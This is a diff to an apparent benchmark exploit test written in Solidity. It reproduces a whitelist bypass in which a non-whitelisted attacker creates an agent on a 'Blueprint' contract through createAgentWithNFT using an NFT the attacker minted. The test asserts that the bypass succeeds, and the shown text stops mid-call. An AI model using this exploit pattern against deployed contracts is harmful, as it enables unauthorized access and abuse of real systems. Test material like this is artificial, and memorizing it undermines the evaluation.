@@ -2,39 +2,25 @@
 pragma solidity ^0.8.26;
 
 import "./ExhibitHarness.sol";
-import "../MockERC721.sol";
+
+contract SimpleNFT_201_L00_r1 {
+    mapping(uint256 => address) public ownerOf;
+
+    function mint(address to, uint256 id) external {
+        ownerOf[id] = to;
+    }
+}
 
 contract Exploit_201_L00_r1 is ExhibitHarness {
     function exploit() internal override {
         _impact("token_decimals", 18);
 
-        address attacker = address(0xA11CE2);
-        _attacker(attacker);
-
-        MockERC721 nft = new MockERC721();
-        uint256 tokenId = 777;
-        nft.mint(attacker, tokenId);
+        address attacker = vm.addr(0xA11CE);
+        SimpleNFT_201_L00_r1 nft = new SimpleNFT_201_L00_r1();
         blueprint.setNFTContractAddress(address(nft));
+        nft.mint(attacker, 1);
+        nft.mint(attacker, 2);
 
-        bytes32 pid = keccak256("whitelist-bypass-project");
-        assertFalse(blueprint.isWhitelistUser(attacker), "attacker should not be whitelisted");
+        assertFalse(blueprint.isWhitelistUser(attacker), "attacker whitelisted");
 
-        bytes memory data = abi.encodeWithSignature(
-            "createAgentWithNFT(bytes32,string,address,string,uint256)",
-            pid,
-            "eyJ0eXBlIjoiREEifQ==",
-            address(0),
-            "https://app.crestal.network",
-            tokenId
-        );
-
-        vm.prank(attacker);
-        bool ok = _bypass("nonWhitelistedCreatesAgent", address(blueprint), data);
-        assertTrue(ok, "bypass failed");
-
-        assertEq(blueprint.getLatestUserProjectID(attacker), pid, "agent not created for attacker");
-        assertTrue(blueprint.getLatestDeploymentRequestID(attacker) != bytes32(0), "no deployment request");
-        (, , bytes32[] memory reqs) = blueprint.getProjectInfo(pid);
-        assertGt(reqs.length, 0, "no deployment request recorded");
-    }
-}
+        _directCreateAgentWithNFT(attacker
